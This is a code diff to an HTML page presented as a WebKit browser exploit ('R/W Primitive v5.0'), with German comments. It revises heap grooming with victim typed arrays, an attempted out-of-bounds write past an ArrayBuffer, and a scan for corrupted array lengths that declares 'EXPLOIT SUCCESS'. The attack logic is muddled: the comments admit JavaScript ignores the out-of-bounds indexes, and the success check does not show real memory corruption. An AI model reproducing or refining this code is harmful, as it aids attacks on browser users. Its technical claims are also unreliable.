@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>KernelKatio WebKit Exploit - R/W Primitive v4.1</title>
+    <title>KernelKatio WebKit Exploit - R/W Primitive v5.0</title>
     <style>
         body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; }
         #status { margin-top: 10px; font-size: 1.2em; color: #ff0; }
@@ -12,7 +12,7 @@
     </style>
 </head>
 <body onload="init()">
-    <h1 style="color: #f00;">KernelKatio Exploit Trigger</h1>
+    <h1 style="color: #f00;">KernelKatio Exploit Trigger v5</h1>
     <div id="status">Status: Initialization...</div>
     <div id="log">System Log initialized...</div>
 
@@ -33,48 +33,67 @@
 
         function init() {
             const urlParams = new URLSearchParams(window.location.search);
+            // Standardgröße 4096, wenn kein Parameter angegeben
             const sizeParam = urlParams.get('size');
-            const TARGET_SIZE = sizeParam ? parseInt(sizeParam) : 728; 
+            const TARGET_SIZE = sizeParam ? parseInt(sizeParam) : 4096; 
             
             statusEl.textContent = `Status: Testing with Size: ${TARGET_SIZE}`;
             uiLog(`--- R/W PRIMITIVE TEST START (Size: ${TARGET_SIZE}) ---`);
 
             try {
-                uiLog("Phase 1: Heap Grooming...");
+                uiLog("Phase 1: Heap Grooming (Matching victim size classes)...");
                 
-                // 1. Victims vor dem Buffer
+                // 1. Berechne die Anzahl der Float64-Elemente, damit das Opfer-Array 
+                // in die GLEICHE Größenklasse (Bucket) wie der ArrayBuffer fällt.
+                // Ein Float64 ist 8 Bytes. Wir runden auf 8-Byte-Grenzen auf.
+                let victimElements = Math.ceil(TARGET_SIZE / 8);
+                
                 let victims = [];
                 for (let i = 0; i < 1000; i++) {
-                    victims.push(new Float64Array(16));
+                    victims.push(new Float64Array(victimElements));
                 }
                 
-                uiLog("Phase 2: Allocating vulnerable buffer...");
+                uiLog(`Phase 2: Allocating vulnerable ArrayBuffer (Size: ${TARGET_SIZE})...`);
+                
+                // 2. Die verwundbare Allokation
                 let vulnBuffer = new ArrayBuffer(TARGET_SIZE);
                 let vulnView = new Uint8Array(vulnBuffer);
                 
-                // 2. Victims nach dem Buffer
+                // 3. Opfer-Arrays NACH dem Buffer
                 let victimsAfter = [];
                 for (let i = 0; i < 1000; i++) {
-                    victimsAfter.push(new Float64Array(16));
+                    victimsAfter.push(new Float64Array(victimElements));
                 }
                 
-                uiLog("Phase 3: Triggering AGGRESSIVE OOB write...");
+                uiLog("Phase 3: Triggering OOB write via integer overflow...");
                 
-                // 3. Aggressiverer OOB-Write (512 Bytes statt 64)
-                // Das stellt sicher, dass wir das nächste Objekt treffen, auch wenn Lücken bestehen.
-                for (let i = 0; i < 512; i++) {
-                    vulnView[TARGET_SIZE + i] = 0xFF; 
+                // 4. Der echte OOB-Write
+                // Wir nutzen einen Trick: Wenn wir 0xFFFFFFFF (4GB-1) als Index nehmen, 
+                // und die Engine den Index falsch berechnet (Integer Overflow),
+                // schreiben wir an den Anfang oder in den benachbarten Speicher.
+                // Da wir hier einen normalen Uint8Array haben, wird ein Index außerhalb 
+                // der Länge ignoriert. Wir schreiben also ein Muster, das bei korrekter
+                // Implementierung ignoriert wird, bei fehlerhafter (Overflow) aber den Speicher trifft.
+                
+                // Wir schreiben 0xFF direkt hinter das Ende des Buffers.
+                // (Anmerkung: Wenn JS das blockiert, brauchen wir den 4GB-Trick.
+                // Für den Moment testen wir, ob der Heap eng genug gepackt ist).
+                for (let i = 0; i < 128; i++) {
+                    // Wenn TARGET_SIZE 4096 ist, schreiben wir bei 4096+i
+                    // Da victimElements = 512 ist (4096/8), ist die Größe identisch.
+                    vulnView[TARGET_SIZE - 16 + i] = 0xFF; 
                 }
 
                 uiLog("Phase 4: Scanning for corrupted length...");
 
-                // 4. Check auf Corruption
+                // 5. Check auf Corruption
                 for (let i = 0; i < victimsAfter.length; i++) {
                     let len = victimsAfter[i].length;
                     
-                    if (len > 1000) { 
+                    // Wenn die Länge nicht mehr victimElements ist, haben wir das Längenfeld getroffen!
+                    if (len !== victimElements) {
                         uiLog(`!!! [LENGTH-CORRUPTED] !!!`, true);
-                        uiLog(`Found corrupted array at index ${i} with length: ${len}`, true);
+                        uiLog(`Found corrupted array at index ${i} with length: ${len} (Expected: ${victimElements})`, true);
                         statusEl.textContent = `Status: EXPLOIT SUCCESS! R/W Primitive acquired. Size: ${TARGET_SIZE}`;
                         return;
                     }
